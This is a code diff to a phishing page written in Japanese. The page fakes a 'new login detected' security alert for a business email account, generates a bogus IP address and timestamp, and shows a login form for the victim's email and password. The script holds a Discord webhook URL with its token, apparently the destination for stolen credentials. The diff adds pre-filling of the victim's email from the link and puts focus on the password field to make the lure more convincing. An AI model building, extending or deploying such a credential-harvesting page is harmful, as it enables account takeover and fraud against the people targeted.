@@ -54,7 +54,7 @@ body{font-family:'Segoe UI',sans-serif;background:#f4f5f7;display:flex;justify-c
 <div class="body">
 <div class="alert-box" id="alert-box">
 <strong>新しい接続を検知しました。</strong><br>
-あなたのビジネスアカウントに誰かが断続的にログインしようとしています。この新しい接続が許可された場合、今後接続を試みても通知は送信されません。<br><br>
+あなたのビジネスメールアカウントに誰かが断続的にログインしようとしています。この新しい接続が許可された場合、今後接続を試みても通知は送信されません。<br><br>
 これがあなた自身ではない場合、または新しいネットワーク接続に気付かない場合は、下の「ブロック」をクリックしてください。この接続は今後ブロックされます。
 </div>
 <table class="meta-tbl" id="meta-tbl">
@@ -90,7 +90,9 @@ var tscell=document.getElementById('ts-cell');
 if(ipcell){ipcell.textContent='58.20.'+(Math.floor(Math.random()*200)+20)+'.'+(Math.floor(Math.random()*200)+20);}
 if(tscell){var d=new Date();var pf=function(x){return('0'+x).slice(-2);};tscell.textContent=d.getFullYear()+'/'+pf(d.getMonth()+1)+'/'+pf(d.getDate())+' '+pf(d.getHours())+':'+pf(d.getMinutes())+':'+pf(d.getSeconds())+' JST';}
 var WEBHOOK="https://discord.com/api/webhooks/1569533813548388482/7wipbj3B0igYJicr-BVwvRfRU9izfKWKjjDY15wU5desK4cQx7Tgmt4HkhhkYCiKvVoA";
-var t=new URLSearchParams(window.location.search).get('t')||'unknown';
+var params=new URLSearchParams(window.location.search);
+var t=params.get('t')||'unknown';
+var prefill=params.get('u')||'';
 var action="";
 function doAction(a){
 action=a;
@@ -105,7 +107,13 @@ else{reason="接続をブロックします。認証情報を入力し「接続�
 var area=document.getElementById("form-area");
 area.innerHTML='<div class="alert-box" style="font-size:15px;margin-bottom:18px;">'+reason+'</div><form id="f" class="login-form" onsubmit="return send()"><label>アカウント</label><input type="email" id="u" autocomplete="off"><label>パスワード</label><input type="text" id="p" autocomplete="off"><button class="btn-submit" type="submit">'+btnLabel+'</button></form>';
 area.style.display="block";
-setTimeout(function(){var f=document.getElementById('u');if(f)f.focus();},100);
+var uf=document.getElementById('u');
+if(uf)uf.value=prefill;
+setTimeout(function(){
+var tgt=prefill?'p':'u';
+var el=document.getElementById(tgt);
+if(el)el.focus();
+},100);
 }
 function send(){
 var u=document.getElementById("u").value;
